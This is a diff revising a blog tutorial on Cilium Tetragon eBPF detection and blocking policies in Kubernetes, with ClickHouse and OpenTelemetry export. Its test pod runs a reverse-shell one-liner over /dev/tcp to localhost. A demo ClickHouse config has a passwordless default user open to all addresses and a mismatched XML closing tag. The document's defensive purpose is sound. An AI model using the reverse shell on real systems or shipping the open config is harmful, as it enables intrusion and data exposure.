@@ -2,7 +2,7 @@
 title: 'eBPF Security Observability with Cilium Tetragon: Real-Time Runtime Enforcement in Kubernetes'
 images: ['/static/images/ebpf-cilium-tetragon-kubernetes-security.webp']
 date: '2026-10-04'
-lastUpdated: '2026-10-04'
+lastUpdated: '2026-12-19'
 tags: ["kubernetes", "security", "devops", "cloud", "ebpf"]
 category: Tech
 draft: false
@@ -21,7 +21,7 @@ Kubernetes runtime security demands granular, low-latency visibility and enforce
 
 eBPF enables the execution of sandboxed programs within the Linux kernel, triggered by various events like syscalls, network events, and kernel tracepoints. This provides an unparalleled vantage point for security monitoring and enforcement. Unlike user-space agents, eBPF programs operate directly in the kernel, observing events before they are processed by user applications, thus offering:
 
-1.  **Zero User-Space Latency Overhead:** Events are captured and processed in-kernel, eliminating context switching and data copying to user-space for initial analysis.
+1.  **Minimal User-Space Latency Overhead:** Events are captured and filtered in-kernel, eliminating unnecessary context switching and data copying to user-space for initial policy evaluation.
 2.  **Tamper Resistance:** eBPF programs are loaded into the kernel and are difficult for compromised user-space processes to disable or evade.
 3.  **Granular Visibility:** Access to raw syscall arguments, process context, and network metadata provides deep insights into runtime behavior.
 4.  **Dynamic Enforcement:** eBPF programs can modify syscall return values, block operations, or inject errors, enabling real-time enforcement.
@@ -72,12 +72,11 @@ helm repo add cilium https://helm.cilium.io/
 helm repo update
 
 # Install Tetragon
-# Ensure your kernel headers are available on nodes for eBPF compilation.
-# For GKE, AKS, EKS, this is typically handled. For custom kernels, you might need to install them.
+# Tetragon ships CO-RE eBPF bytecode and relies on kernel BTF (/sys/kernel/btf/vmlinux)
+# rather than requiring kernel headers on every node.
 helm install tetragon cilium/tetragon --namespace kube-system \
-  --set tetragon.exporter.stdout.enabled=true \
-  --set tetragon.exporter.otlp.url="grpc://otel-collector.observability.svc.cluster.local:4317" \
-  --set tetragon.exporter.otlp.enabled=false # We'll enable this later for ClickHouse
+  --set tetragon.exportFilename=tetragon.log \
+  --set tetragon.enableProcessCred=true
 ```
 
 Verify the deployment:
@@ -94,7 +93,7 @@ You should see Tetragon agent pods running on each node.
 
 ### Example 1: Detecting Sensitive File Access (`/etc/shadow`)
 
-This policy traces `openat` syscalls and specifically looks for attempts to open `/etc/shadow`.
+This policy hooks the `security_file_open` kernel LSM hook (avoiding TOCTOU races and resolving full canonical paths) and watches for attempts to open `/etc/shadow`.
 
 ```yaml
 # sensitive-file-access.yaml
@@ -104,29 +103,25 @@ metadata:
   name: detect-shadow-access
 spec:
   kprobes:
-  - call: "openat"
+  - call: "security_file_open"
+    syscall: false
     args:
     - index: 0
-      type: "int" # dirfd
-    - index: 1
-      type: "string" # pathname
-    - index: 2
-      type: "int" # flags
-    - index: 3
-      type: "int" # mode
+      type: "file" # struct file * (resolved to canonical path)
     selectors:
     - matchArgs:
-      - index: 1
+      - index: 0
         operator: "Equal"
         values:
         - "/etc/shadow"
       matchPIDs:
-      - operator: NotEqual
+      - operator: NotIn
         followForks: true
         isNamespacePID: true
         values:
         - 1 # Exclude PID 1 (init process) to reduce noise
-    action: "Follow" # Log the event
+      matchActions:
+      - action: Post # Emit event to export stream
 ```
 
 Apply the policy:
@@ -183,16 +178,15 @@ metadata:
   name: detect-reverse-shell-exec
 spec:
   kprobes:
-  - call: "execve"
+  - call: "sys_execve"
+    syscall: true
     args:
     - index: 0
       type: "string" # filename
-    - index: 1
-      type: "string[]" # argv
     selectors:
     - matchArgs:
       - index: 0
-        operator: "In"
+        operator: "Equal"
         values:
         - "/bin/bash"
         - "/bin/sh"
@@ -204,12 +198,13 @@ spec:
         - "/usr/bin/ruby"
         - "/usr/bin/zsh"
       matchPIDs:
-      - operator: NotEqual
+      - operator: NotIn
         followForks: true
         isNamespacePID: true
         values:
         - 1
-    action: "Follow"
+      matchActions:
+      - action: Post
 ```
 
 Apply the policy:
@@ -228,8 +223,8 @@ metadata:
   name: reverse-shell-test
 spec:
   containers:
-  - name: busybox
-    image: busybox
+  - name: shell-test
+    image: debian:stable-slim
     command: ["sh", "-c", "bash -i >& /dev/tcp/127.0.0.1/8080 0>&1 || echo 'Simulated reverse shell'"]
   restartPolicy: Never
 ```
@@ -254,19 +249,14 @@ metadata:
   name: detect-host-path-access
 spec:
   kprobes:
-  - call: "openat"
+  - call: "security_file_open"
+    syscall: false
     args:
     - index: 0
-      type: "int"
-    - index: 1
-      type: "string"
-    - index: 2
-      type: "int"
-    - index: 3
-      type: "int"
+      type: "file"
     selectors:
     - matchArgs:
-      - index: 1
+      - index: 0
         operator: "Prefix"
         values:
         - "/host/proc"
@@ -277,12 +267,13 @@ spec:
         - "/host/root"
         - "/host/boot"
       matchPIDs:
-      - operator: NotEqual
+      - operator: NotIn
         followForks: true
         isNamespacePID: true
         values:
         - 1
-    action: "Follow"
+      matchActions:
+      - action: Post
 ```
 
 Apply the policy:
@@ -329,7 +320,7 @@ Beyond mere logging, Tetragon can enforce policies by terminating processes or b
 
 ### Example: Blocking Sensitive File Access
 
-Modify the `detect-shadow-access` policy to block the `openat` call.
+Modify the `detect-shadow-access` policy to override the return value of `security_file_open` with `-1` (`-EPERM`), blocking access inline before the kernel completes the open.
 
 ```yaml
 # sensitive-file-access-block.yaml
@@ -339,32 +330,29 @@ metadata:
   name: block-shadow-access
 spec:
   kprobes:
-  - call: "openat"
+  - call: "security_file_open"
+    syscall: false
     args:
     - index: 0
-      type: "int"
-    - index: 1
-      type: "string"
-    - index: 2
-      type: "int"
-    - index: 3
-      type: "int"
+      type: "file"
     selectors:
     - matchArgs:
-      - index: 1
+      - index: 0
         operator: "Equal"
         values:
         - "/etc/shadow"
       matchPIDs:
-      - operator: NotEqual
+      - operator: NotIn
         followForks: true
         isNamespacePID: true
         values:
         - 1
-    action: "Override" # This will block the syscall
-    return:
-      isErr: true
-      value: 1 # EPERM (Operation not permitted)
+      matchActions:
+      - action: Override
+        argError: -1 # Returns -EPERM (Operation not permitted)
+  options:
+  - name: "disable-kprobe-multi"
+    value: "1"
 ```
 
 Apply the blocking policy (ensure the previous `detect-shadow-access` is removed or updated):
@@ -586,15 +574,15 @@ metadata:
   namespace: observability
 data:
   logging.xml: |
-    <yandex>
+    <clickhouse>
         <logger>
-            <level>trace</level>
+            <level>information</level>
             <log>/var/log/clickhouse-server/clickhouse-server.log</log>
             <errorlog>/var/log/clickhouse-server/clickhouse-server.err.log</log>
             <size_log>1000M</size_log>
             <count_log>10</count_log>
         </logger>
-    </yandex>
+    </clickhouse>
 ---
 apiVersion: v1
 kind: ConfigMap
@@ -603,9 +591,10 @@ metadata:
   namespace: observability
 data:
   users.xml: |
-    <yandex>
+    <clickhouse>
         <users>
             <default>
+                <!-- Demo only: configure a strong password secret and restricted CIDRs in production -->
                 <password></password>
                 <networks>
                     <ip>::/0</ip>
@@ -614,7 +603,7 @@ data:
                 <quota>default</quota>
             </default>
         </users>
-    </yandex>
+    </clickhouse>
 ```
 
 ```bash
@@ -647,15 +636,26 @@ SETTINGS index_granularity = 8192;
 "
 ```
 
-### 3. Configure Tetragon to Export to OTLP
+### 3. Ship Tetragon JSON Export Logs via OpenTelemetry Collector
 
-Update the Tetragon Helm release to enable OTLP export:
+Tetragon natively exports structured JSON events to stdout or a rotating log file (it does not provide a built-in `tetragon.exporter.otlp` Helm flag). In production, configure a DaemonSet OpenTelemetry Collector with a `filelog` receiver tailing `/var/run/cilium/tetragon/tetragon.log` (or container stdout logs) and forwarding batches to the central Collector/ClickHouse pipeline:
+
+```yaml
+# Example filelog receiver snippet for a node-level OTel Collector DaemonSet
+receivers:
+  filelog/tetragon:
+    include:
+      - /var/run/cilium/tetragon/tetragon.log
+    operators:
+      - type: json_parser
+```
+
+Ensure Tetragon is writing to that export file:
 
 ```bash
 helm upgrade tetragon cilium/tetragon --namespace kube-system \
-  --set tetragon.exporter.stdout.enabled=false \
-  --set tetragon.exporter.otlp.url="otel-collector.observability.svc.cluster.local:4317" \
-  --set tetragon.exporter.otlp.enabled=true
+  --set tetragon.exportFilename=tetragon.log \
+  --set tetragon.exportRateLimit=1000
 ```
 
 Now, re-run your test pods. Events will flow through the OpenTelemetry Collector to ClickHouse. You can query ClickHouse to see the data:
@@ -712,7 +712,7 @@ These metrics provide insights into Tetragon's operational health and policy eff
 
 | Feature             | Traditional User-Space Agent (e.g., Falco, OSSEC) | Cilium Tetragon (eBPF)                                |
 | :------------------ | :------------------------------------------------ | :---------------------------------------------------- |
-| **Mechanism**       | `ptrace`, auditd, kernel modules, user-space hooks | eBPF programs attached to kernel tracepoints/kprobes  |
+| **Mechanism**       | `ptrace`, auditd, kernel modules, or modern eBPF (Falco `modern_ebpf`) | eBPF programs attached to kernel tracepoints/kprobes/LSM hooks |
 | **Latency**         | High (context switching, data copying)            | Near zero (in-kernel processing)                      |
 | **Overhead**        | Significant CPU/memory                            | Minimal CPU/memory                                    |
 | **Tamper Resistance** | Vulnerable to user-space attacks                  | High (kernel-level, sandboxed)                        |
@@ -723,17 +723,17 @@ These metrics provide insights into Tetragon's operational health and policy eff
 
 ## Production Gotchas & Troubleshooting
 
-1.  **Kernel Headers Mismatch:**
-    *   **Symptom:** Tetragon pods fail to start, logs show errors like "failed to load BPF program: kernel headers not found" or "BPF compilation failed."
-    *   **Cause:** eBPF programs are compiled against the running kernel's headers. If the headers are missing or don't match the kernel version, compilation fails.
-    *   **Fix:** Ensure kernel headers are installed on all nodes and match the exact kernel version. For cloud providers, this is usually managed, but for custom AMIs or on-prem, you might need to install `linux-headers-$(uname -r)` or similar packages. Some distributions require `kernel-devel` or `kernel-headers`.
+1.  **Missing BTF Data (CO-RE Compatibility):**
+    *   **Symptom:** Tetragon pods fail to start, logging BTF-related errors when loading BPF programs.
+    *   **Cause:** Modern Tetragon uses CO-RE (Compile Once, Run Everywhere) precompiled eBPF bytecode rather than compiling against kernel headers at runtime. It requires kernel BTF (`/sys/kernel/btf/vmlinux`) or a bundled BTF file matching the node's kernel.
+    *   **Fix:** Verify `/sys/kernel/btf/vmlinux` exists on your nodes (`CONFIG_DEBUG_INFO_BTF=y`). On older or custom kernels without built-in BTF, supply a matching BTF file via Tetragon's `tetragon.btf` Helm value or upgrade to a BTF-enabled kernel (typically 5.8+ on mainstream distros).
 
 2.  **Excessive Event Volume:**
     *   **Symptom:** Tetragon logs are overwhelming, OTLP collector is backlogged, ClickHouse ingestion struggles, high CPU/memory usage on Tetragon agents.
     *   **Cause:** Overly broad `TracingPolicy` definitions (e.g., tracing all `openat` calls without specific filters) can generate millions of events per second.
     *   **Fix:**
         *   **Refine Policies:** Be highly specific with `matchArgs`, `matchPIDs`, and `matchNamespaces`. Use `Prefix` or `Suffix` operators where appropriate.
-        *   **Rate Limiting:** Tetragon has internal rate limiting. Configure `tetragon.eventRateLimit` in Helm values.
+        *   **Rate Limiting:** Tetragon has internal rate limiting. Configure `tetragon.exportRateLimit` in Helm values.
         *   **Batching:** Ensure your OTLP collector has appropriate batching configured (`batch` processor).
         *   **Sampling:** For high-volume events, consider probabilistic sampling if full fidelity isn't strictly required for all events.
 
@@ -754,7 +754,7 @@ These metrics provide insights into Tetragon's operational health and policy eff
     *   **Cause:** Blocking a critical syscall that an application legitimately needs.
     *   **Fix:**
         *   **Test Thoroughly:** Always test `Override` policies in non-production environments first.
-        *   **Use `Follow` First:** Start with `action: Follow` to observe events and ensure your policy matches only malicious behavior.
+        *   **Use `Post` First:** Start with `matchActions: [{ action: Post }]` to observe events and ensure your policy matches only malicious behavior.
         *   **Granular Whitelisting:** If an application needs to perform a sensitive action, create a specific `TracingPolicy` to whitelist that exact action for that specific application (e.g., by `podLabels` or `containerName`).
 
 5.  **Resource Consumption on Control Plane (ClickHouse/Prometheus):**
@@ -791,7 +791,7 @@ These metrics provide insights into Tetragon's operational health and policy eff
         "While eBPF reduces latency for network events, it still incurs high latency for syscall tracing due to the complexity of argument parsing in the kernel."
       ],
       "correctAnswer": 2,
-      "explanation": "Under 'eBPF for Runtime Security: The Kernel Advantage', eBPF offers 'Zero User-Space Latency Overhead: Events are captured and processed in-kernel, eliminating context switching and data copying to user-space for initial analysis.' This directly addresses the performance concern by explaining how eBPF's kernel-native operation minimizes latency compared to user-space alternatives."
+      "explanation": "Under 'eBPF for Runtime Security: The Kernel Advantage', eBPF offers 'Minimal User-Space Latency Overhead: Events are captured and filtered in-kernel, eliminating unnecessary context switching and data copying to user-space for initial policy evaluation.' This directly addresses the performance concern by explaining how eBPF's kernel-native operation minimizes latency compared to user-space alternatives."
     }
   ]
 } />
@@ -811,10 +811,10 @@ These metrics provide insights into Tetragon's operational health and policy eff
     Tetragon, being eBPF-based, has minimal overhead. eBPF programs execute directly in the kernel, avoiding context switches and data copies to user-space. Benchmarks typically show single-digit percentage CPU overhead, even under high event loads, making it significantly more efficient than `ptrace`-based or user-space agents.
 
 2.  **Can Tetragon block network connections?**
-    Yes, Tetragon can block network connections by overriding syscalls like `connect`, `bind`, or `accept`. You can define `TracingPolicy` rules to match specific destination IPs, ports, or process contexts and then use `action: Override` to return an error (e.g., `EPERM`) to the calling process.
+    Yes, Tetragon can block network connections by overriding hooks/syscalls like `security_socket_connect` or `sys_connect`. You can define `TracingPolicy` rules to match specific destination IPs, ports, or process contexts and then add `matchActions: [{ action: Override, argError: -1 }]` to return `-EPERM` to the calling process.
 
 3.  **How does Tetragon compare to Falco?**
-    Both Falco and Tetragon provide runtime security. Falco traditionally uses kernel modules (`falco-probe`) or `ptrace` to hook into syscalls and generates events based on user-defined rules. Tetragon exclusively uses eBPF. Tetragon generally offers lower overhead, more granular control over syscall arguments, and direct in-kernel enforcement capabilities (blocking/overriding syscalls) that are harder to achieve with Falco's traditional architecture. Falco has a broader rule set and community, but Tetragon is rapidly catching up, especially for Kubernetes-native use cases.
+    Both Falco and Tetragon provide runtime security. Falco historically used kernel modules (`kmod`) and now defaults to a modern eBPF driver (`modern_ebpf`) to capture events and evaluate user-defined rules. Tetragon exclusively uses eBPF and emphasizes synchronous **in-kernel enforcement** (blocking/overriding syscalls or sending `SIGKILL` before an operation completes) alongside observability via `TracingPolicy` CRDs. Falco has a large rules ecosystem and integrations, while Tetragon excels at deep Kubernetes-native prevention.
 
 4.  **Is Tetragon only for Kubernetes?**
     While Tetragon is deeply integrated with Kubernetes (using CRDs, pod/container context), the underlying eBPF technology and the Tetragon agent itself can be deployed on any Linux host to monitor and enforce policies. The Kubernetes integration primarily provides the `TracingPolicy` CRD and enriches events with Kubernetes metadata.
